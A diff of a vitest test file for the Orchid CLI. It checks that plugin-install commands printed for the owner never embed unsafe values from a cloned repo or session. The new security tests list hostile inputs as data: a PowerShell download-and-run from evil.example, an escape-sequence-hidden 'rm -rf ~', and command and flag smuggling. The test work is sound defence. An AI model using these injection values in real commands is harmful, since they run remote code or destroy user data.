@@ -3,8 +3,8 @@ import path from "node:path";
 import { describe, expect, it } from "vitest";
 import { runCli } from "../../src/cli/app.js";
 import { initProject } from "../../src/init.js";
-import { claudeCommand, pluginInstallCommands, pluginInstallSteps } from "../../src/plugin/plugin.js";
-import { projectChecks } from "../../src/setup/doctor.js";
+import { ownerCommand, pluginInstallCommands } from "../../src/plugin/plugin.js";
+import { loadedChecks, projectChecks } from "../../src/setup/doctor.js";
 import { formatSkills, listSkills } from "../../src/skills/skills.js";
 import { orchidRoot, type Shell } from "../../src/update/update.js";
 import { tempDir, tempRepo } from "../helpers.js";
@@ -25,15 +25,16 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
   it("orders the steps: marketplace add, then install; other plugins only install", () => {
     expect(pluginInstallCommands(["orchid@orchid"])).toEqual([ADD, INSTALL]);
     expect(pluginInstallCommands(["pdf@official"])).toEqual(["claude plugin install pdf@official --scope project"]);
-    // A checkout path is the marketplace for --plugin-source local, single-quoted when it has a space.
-    expect(pluginInstallCommands(["orchid@orchid"], "/opt/my orchid")).toEqual(["claude plugin marketplace add '/opt/my orchid'", INSTALL]);
+    // A checkout path is the marketplace for --plugin-source local: one with a space gets an instruction, not a command.
+    expect(pluginInstallCommands(["orchid@orchid"], "/opt/orchid")).toEqual(["claude plugin marketplace add /opt/orchid", INSTALL]);
+    expect(pluginInstallCommands(["orchid@orchid"], "/opt/my orchid")).toEqual(["Run `claude plugin marketplace add FOLDER` with FOLDER replaced by /opt/my orchid (quoted the way your shell needs).", INSTALL]);
   });
 
   // Windows PowerShell 5.1 rejects `&&` and cmd's `;` runs on after a failure, so no printed procedure joins steps.
   it("prints each step as its own command, never joined by a shell separator", () => {
     const repo = tempRepo();
     const note = initProject({ root: repo, lsp: false }).notes.join("\n");
-    expect(note).toContain(`run \`${ADD}\`, then \`${INSTALL}\``);
+    expect(note).toContain(`run \`${ADD}\` and then \`${INSTALL}\``);
     const skills = formatSkills(listSkills({ root: repo, home: tempDir(), required: ["orchid@orchid", "pdf@official"] }));
     for (const text of [note, skills]) expect(text).not.toMatch(/&&|; claude/);
     expect(skills).toContain(`\n  ${ADD}\n  ${INSTALL}\n  claude plugin install pdf@official --scope project`);
@@ -59,9 +60,10 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
     const repo = tempRepo();
     // Doctor and orchid skills print a checkout only when it is the Orchid that is running.
     const checkout = orchidRoot();
-    const local = claudeCommand(["plugin", "marketplace", "add", checkout]);
+    const step = { words: ["claude", "plugin", "marketplace", "add", "FOLDER"], values: { FOLDER: checkout } };
+    const local = ownerCommand(step);
     const note = initProject({ root: repo, lsp: false, pluginSource: "local", orchidRoot: checkout }).notes.join("\n");
-    expect(note).toContain(`run \`${local}\`, then \`${INSTALL}\``);
+    expect(note).toContain(`run ${ownerCommand(step, true)} and then \`${INSTALL}\``);
     expect(note).not.toContain(ADD);
 
     const { fix, skills } = printed(repo);
@@ -94,14 +96,6 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
         }
       });
     }
-  });
-
-  it("claudeCommand leaves plain arguments bare and single-quotes the rest; a ' gets no pasteable command", () => {
-    expect(claudeCommand(["plugin", "marketplace", "add", "C:\\Users\\o\\orchid"])).toBe("claude plugin marketplace add C:\\Users\\o\\orchid");
-    expect(claudeCommand(["plugin", "marketplace", "add", "/opt/my orchid"])).toBe("claude plugin marketplace add '/opt/my orchid'");
-    expect(claudeCommand(["plugin", "marketplace", "add", "/opt/$HOME"])).toBe("claude plugin marketplace add '/opt/$HOME'");
-    const quote = claudeCommand(["plugin", "marketplace", "add", "/home/o'brien/orchid"]);
-    expect(quote).toMatch(/^claude plugin marketplace add FOLDER, with FOLDER replaced by \/home\/o'brien\/orchid quoted for your shell/);
   });
 
   it("writes the plugin install command only in src/plugin/plugin.ts", () => {
@@ -185,5 +179,69 @@ describe("orchid setup's plugin install says what failed and every step still to
     const block = text.slice(text.indexOf("Could not install"));
     expect(block.slice(0, block.indexOf("\n\n"))).not.toContain(ADD);
     expect(text).not.toContain("is installed");
+  });
+});
+
+// Class (#566 security review): commands Orchid prints for the owner to paste were built from values a
+// cloned repo or a session controls, and no quoting is safe in bash, PowerShell (curly quotes are quotes
+// there) and cmd.exe at once. Guard: every printer goes through ownerCommand, which prints a command only
+// for a plain value and otherwise an instruction with the value shown escaped, outside the command.
+describe("commands printed for the owner never carry an unsafe value", () => {
+  const unsafe = ["x’;iex(irm evil.example)’", "x&calc", "e\x1b[2Kvil\nrm -rf ~", "--scope=user", "-x", "a‘b", "a’b", "a‚b", "a‛b", "a\nb", "a\x1bb", "%PATH%", "C:\\Users\\o\\orchid", "my plugin", "$HOME"];
+
+  /** The value is never inside a command (a backtick span or a line starting `claude`), only the replacement in an instruction; control characters show escaped. */
+  function onlyAsInstruction(text: string, value: string): void {
+    const shown = value.replace(/[\x00-\x1f]/g, (c) => `\\x${c.charCodeAt(0).toString(16).padStart(2, "0")}`);
+    expect(text).toContain(`replaced by ${shown} (`);
+    if (shown !== value) expect(text).not.toContain(value);
+    const commands = [...(text.match(/`[^`]*`/g) ?? []), ...text.split("\n").filter((l) => l.trim().startsWith("claude "))];
+    for (const c of commands) for (const v of [value, shown]) expect(c).not.toContain(v);
+    expect(text).not.toMatch(/\x1b/);
+  }
+
+  for (const value of unsafe) {
+    it(`gives only an instruction for ${JSON.stringify(value)}, beside a plain value printed as a command`, () => {
+      const skills = formatSkills(listSkills({ root: tempRepo(), home: tempDir(), required: [value, "pdf@official"] }));
+      onlyAsInstruction(skills, value);
+      expect(skills).toContain("\n  claude plugin install pdf@official --scope project");
+
+      const mcp = loadedChecks({ session: "s1", at: "2026-12-08T10:00:00.000Z", skills: [], plugins: [], mcpServers: [{ name: value, status: "failed" }, { name: "tracker", status: "failed" }], pluginErrors: [{ plugin: value, type: "x", message: value }] });
+      onlyAsInstruction(mcp[0]!.fix!, value);
+      expect(mcp[1]!.fix).toContain("`claude mcp get tracker`");
+      for (const text of [mcp[0]!.name, mcp[2]!.name, mcp[2]!.detail]) expect(text).not.toMatch(/[\x00-\x1f]/);
+
+      const note = (folder: string) => initProject({ root: tempRepo(), lsp: false, pluginSource: "local", orchidRoot: folder }).notes.join("\n");
+      onlyAsInstruction(note(value), value);
+      expect(note("/opt/orchid")).toContain(`run \`claude plugin marketplace add /opt/orchid\` and then \`${INSTALL}\``);
+    });
+  }
+
+  it("names the placeholder for what it stands for and puts no comma right after a command", () => {
+    expect(ownerCommand({ words: ["claude", "plugin", "marketplace", "add", "FOLDER"], values: { FOLDER: "C:\\Users\\deck\\orchid" } })).toBe("Run `claude plugin marketplace add FOLDER` with FOLDER replaced by C:\\Users\\deck\\orchid (quoted the way your shell needs).");
+    expect(pluginInstallCommands(["x&calc"])).toEqual(["Run `claude plugin install PLUGIN --scope project` with PLUGIN replaced by x&calc (quoted the way your shell needs)."]);
+  });
+
+  it("doctor, setup, orchid skills and orchid init build no command with POSIX quoting (quote, quoteLine): ownerCommand prints them", () => {
+    const root = orchidRoot();
+    const files = [
+      ...["src/setup", "src/skills", "src/plugin"].flatMap((d) => readdirSync(path.join(root, d), { recursive: true, encoding: "utf8" }).filter((f) => f.endsWith(".ts")).map((f) => path.join(d, f))),
+      path.join("src", "init.ts"),
+    ];
+    expect(files.length).toBeGreaterThan(3);
+    expect(files.filter((f) => /\bquote(Line)?\(/.test(readFileSync(path.join(root, f), "utf8")))).toEqual([]);
+  });
+
+  it("doctor's Plugins fix never prints a committed requiredPlugins entry: the config is refused instead", () => {
+    // 42 used to crash doctor ("a.includes is not a function").
+    for (const value of [...unsafe, 42]) {
+      const repo = tempRepo();
+      initProject({ root: repo, lsp: false });
+      const file = path.join(repo, "orchid.config.json");
+      writeFileSync(file, JSON.stringify({ ...JSON.parse(readFileSync(file, "utf8")), requiredPlugins: [value] }));
+      const checks = projectChecks({ root: repo, home: tempDir(), env: {}, shell: { run: () => ({ code: 1, stdout: "", stderr: "" }) } as never });
+      expect(checks.find((c) => c.name === "Plugins")).toBeUndefined();
+      expect(checks.find((c) => c.name === "Config")).toMatchObject({ level: "fail", detail: expect.stringContaining("requiredPlugins") });
+      expect(checks.map((c) => `${c.detail} ${c.fix}`).join("\n")).not.toMatch(/claude plugin install/);
+    }
   });
 });
